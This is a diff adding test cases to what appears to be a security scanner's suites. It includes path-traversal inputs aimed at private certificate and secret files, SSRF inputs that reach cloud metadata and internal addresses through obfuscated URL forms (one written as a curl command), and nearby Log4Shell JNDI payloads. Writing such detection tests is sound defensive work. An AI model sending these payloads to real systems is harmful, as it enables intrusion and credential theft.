@@ -220,6 +220,13 @@ TRAVERSAL_SUITE = [
     ("trav_deep_padding", "url_path", "/" + "a/../../" * 20 + "etc/passwd"),
     ("trav_single_step_secret", "request_body", "../config/secrets.yml"),
     ("trav_single_step_ordinary_file", "request_body", "../styles.css"),
+    ("trav_secret_directory_certificate", "request_body", "../ssl/private/server.crt"),
+    (
+        "trav_secret_directory_deep_certificate",
+        "query_param",
+        "../private/a/b/c/d/s.crt",
+    ),
+    ("trav_public_certificate_link", "request_body", "../certs/ca.crt"),
 ]
 
 INCLUSION_SUITE = [
@@ -248,6 +255,28 @@ INCLUSION_SUITE = [
 ]
 
 MISC_INJECTION_SUITE = [
+    (
+        "ssrf_metadata_prose_host",
+        "request_body",
+        "curl 169.254.169.254/latest/meta-data/",
+    ),
+    ("ssrf_special_scheme_one_slash", "query_param", "http:/169.254.169.254/latest"),
+    ("ssrf_special_scheme_no_slash", "request_body", "http:169.254.169.254/latest"),
+    ("ssrf_localhost_subdomain", "request_body", "http://foo.localhost/"),
+    ("ssrf_scheme_relative_userinfo", "query_param", "//user@172.16.0.1/latest"),
+    (
+        "ssrf_json_escaped_userinfo",
+        "request_body",
+        '{"u":"http:\\/\\/user@169.254.169.254\\/latest"}',
+    ),
+    ("ssrf_ipv6_zone_id", "request_body", "http://[fe80::1%25eth0]/"),
+    ("ssrf_ipv6_empty_zone_clean", "request_body", "http://[fe80::1%25]/"),
+    ("ssrf_ipv4_mapped_hex", "query_param", "http://[::ffff:a9fe:a9fe]/"),
+    ("ssrf_nat64_embedded", "request_body", "http://[64:ff9b::a9fe:a9fe]/"),
+    ("ssrf_shared_address_space", "request_body", "http://100.64.0.1/"),
+    ("ssrf_sentence_final_dot", "header", "My server is 10.0.0.1."),
+    ("ssrf_public_host_clean", "request_body", "http://8.8.8.8/"),
+    ("ssrf_version_string_clean", "request_body", "version 1.2.3.4 released"),
     ("log4shell_jndi_ldap", "header", "${jndi:ldap://10.0.0.1/a}"),
     (
         "log4shell_jndi_obfuscated",
